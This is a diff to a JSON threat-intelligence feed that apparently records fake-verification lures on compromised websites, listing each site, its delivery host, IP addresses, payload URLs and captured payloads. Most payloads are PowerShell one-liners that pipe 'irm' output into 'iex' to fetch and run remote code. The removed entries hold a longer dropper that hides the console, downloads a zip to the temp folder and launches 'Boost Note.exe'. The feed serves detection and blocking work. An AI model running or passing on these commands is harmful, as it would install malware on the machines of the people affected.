@@ -1,5 +1,88 @@
 [
   {
+    "UrlDomain": "cubangovidros.com.br",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/6ae84369bb5aa5a7"
+    ],
+    "IP": [
+      "162.241.203.20"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/6ae84369bb5aa5a7')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/6ae84369bb5aa5a7"
+    ],
+    "ReportId": "cmx10ua6h04h80omlb4mxomfq",
+    "ScannedAt": "2026-11-28T23:08:26.051000+00:00"
+  },
+  {
+    "UrlDomain": "kovex-vb.sk",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/0273032ccfc498f2"
+    ],
+    "IP": [
+      "37.9.175.156"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/0273032ccfc498f2')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/0273032ccfc498f2"
+    ],
+    "ReportId": "cmx10s1q904eg0oml2v1kaqd6",
+    "ScannedAt": "2026-11-28T23:06:41.789000+00:00"
+  },
+  {
+    "UrlDomain": "epimoule.com",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/67416cd003c63d88"
+    ],
+    "IP": [
+      "51.210.181.194"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/67416cd003c63d88')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/67416cd003c63d88"
+    ],
+    "ReportId": "cmx10qebv04cx0omllurpktg3",
+    "ScannedAt": "2026-11-28T23:05:24.733000+00:00"
+  },
+  {
+    "UrlDomain": "unitedtransport.co.in",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "46.28.45.202"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/b0d21e478c58debc",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29931782",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/b0d21e478c58debc'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/b0d21e478c58debc"
+    ],
+    "ReportId": "cmx10nxpq04ap0omlbdjydasj",
+    "ScannedAt": "2026-11-28T23:03:29.963000+00:00"
+  },
+  {
     "UrlDomain": "houston-leads.org",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -5348,43 +5431,5 @@
     ],
     "ReportId": "cmwr2ypwb29gj0omlf48po5rs",
     "ScannedAt": "2026-11-22T00:10:10.523000+00:00"
-  },
-  {
-    "UrlDomain": "arushataxiservice.com",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "40.160.21.52"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwr1e0hk28uo0omlsv4p1gom",
-    "ScannedAt": "2026-11-21T23:26:04.830000+00:00"
-  },
-  {
-    "UrlDomain": "patcore.net",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "162.0.235.198"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwr1ddfx28u30oml4qgsvp8u",
-    "ScannedAt": "2026-11-21T23:25:34.994000+00:00"
   }
 ]
